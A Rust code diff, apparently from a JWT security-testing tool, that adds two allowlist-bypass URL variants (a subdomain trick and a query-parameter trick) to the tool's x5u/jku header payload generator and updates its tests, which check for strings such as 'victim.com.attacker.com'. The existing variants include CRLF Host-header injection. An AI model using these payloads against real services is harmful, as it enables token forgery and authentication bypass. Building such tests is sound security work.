@@ -256,6 +256,9 @@ pub fn generate_url_payload(
             format!("{}://{}{}{}", protocol, trust_domain, "Z", domain),
             format!("{protocol}://{trust_domain}@{domain}"),
             format!("{protocol}://{trust_domain}%0d%0aHost: {domain}"),
+            // Naive prefix/substring allowlists may trust these attacker hosts.
+            format!("{protocol}://{trust_domain}.{domain}"),
+            format!("{protocol}://{domain}/?trusted={trust_domain}"),
         ];
 
         for url in &bypass_urls {
@@ -2232,11 +2235,11 @@ mod tests {
         );
         assert!(result.is_ok());
         let payloads = result.unwrap();
-        // Expected: basic, bypass_z, bypass_at, crlf = 4 payloads
+        // Expected: the basic URL and five host-validation bypass variants.
         assert_eq!(
             payloads.len(),
-            4,
-            "Unexpected number of payloads for x5u with trust domain"
+            6,
+            "unexpected x5u payload count with trust domain"
         );
 
         let basic_payload = payloads
@@ -2288,6 +2291,24 @@ mod tests {
             }),
             "Bypass payload with CRLF not found"
         );
+        assert!(payloads.iter().any(|p| {
+            get_header_from_token(p)
+                .unwrap()
+                .get("x5u")
+                .unwrap()
+                .as_str()
+                .unwrap()
+                .contains("victim.com.attacker.com")
+        }));
+        assert!(payloads.iter().any(|p| {
+            get_header_from_token(p)
+                .unwrap()
+                .get("x5u")
+                .unwrap()
+                .as_str()
+                .unwrap()
+                .contains("?trusted=victim.com")
+        }));
     }
 
     #[test]
@@ -2526,7 +2547,7 @@ mod tests {
         );
         assert!(result.is_ok());
         let payloads = result.unwrap();
-        assert_eq!(payloads.len(), 4, "Expected 4 JKU payloads");
+        assert_eq!(payloads.len(), 6, "Expected JKU base and bypass payloads");
         assert!(payloads.iter().all(|p| {
             let header = get_header_from_token(p).unwrap();
             header.as_object().unwrap().contains_key("jku")
@@ -2548,8 +2569,8 @@ mod tests {
         let payloads = result.unwrap();
         assert_eq!(
             payloads.len(),
-            3 + 4,
-            "Expected 3 'none' + 4 'x5u' payloads"
+            3 + 6,
+            "Expected 3 'none' + 6 'x5u' payloads"
         );
         assert!(payloads.iter().any(|p| {
             let header = get_header_from_token(p).unwrap();
